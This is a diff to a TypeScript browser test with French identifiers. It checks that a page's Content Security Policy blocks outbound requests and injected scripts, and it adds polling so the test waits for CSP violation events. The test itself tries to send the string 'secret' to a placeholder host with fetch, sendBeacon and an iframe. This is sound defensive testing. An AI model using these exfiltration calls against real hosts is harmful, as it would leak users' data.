@@ -11,6 +11,9 @@ async function enfermee(page: Page, erreurs: string[]): Promise<void> {
   expect(erreurs, "une vraie partie ne demande rien d'interdit").toEqual([]);
   const refus = await page.evaluate(async () => {
     const vus = new Set<string>();
+    /** Un cadre suit la règle générale : certains navigateurs donnent son nom à elle. */
+    const cadres = /^(frame|child|default)-src$/;
+    const manque = (): string[] => [...["connect-src", "img-src"].filter((regle) => !vus.has(regle)), ...([...vus].some((regle) => cadres.test(regle)) ? [] : ["frame-src"])];
     document.addEventListener("securitypolicyviolation", (e) => vus.add(e.effectiveDirective));
     await fetch("https://ailleurs.invalid/", { method: "POST", body: "secret", mode: "no-cors" }).catch(() => {});
     navigator.sendBeacon("https://ailleurs.invalid/", "secret");
@@ -24,12 +27,12 @@ async function enfermee(page: Page, erreurs: string[]): Promise<void> {
     const cadre = document.createElement("iframe");
     cadre.src = "https://ailleurs.invalid/";
     document.body.append(cadre);
+    // Le script glissé aurait largement le temps de se lancer. Les refus arrivent un par un, plus tard sur un ordinateur chargé.
     await new Promise((fini) => setTimeout(fini, 500));
-    return { vus: [...vus], intrus: "intrus" in window };
+    for (let i = 0; i < 50 && manque().length; i++) await new Promise((fini) => setTimeout(fini, 100));
+    return { manque: manque(), vus: [...vus].join(", "), intrus: "intrus" in window };
   });
-  expect(refus.vus).toEqual(expect.arrayContaining(["connect-src", "img-src"]));
-  // Un cadre suit la règle générale : certains navigateurs donnent son nom à elle.
-  expect(refus.vus.some((regle) => /^(frame|child|default)-src$/.test(regle)), refus.vus.join(", ")).toBe(true);
+  expect(refus.manque, `refusés : ${refus.vus}`).toEqual([]);
   expect(refus.intrus).toBe(false);
   await page.goto("about:blank");
   erreurs.length = 0;
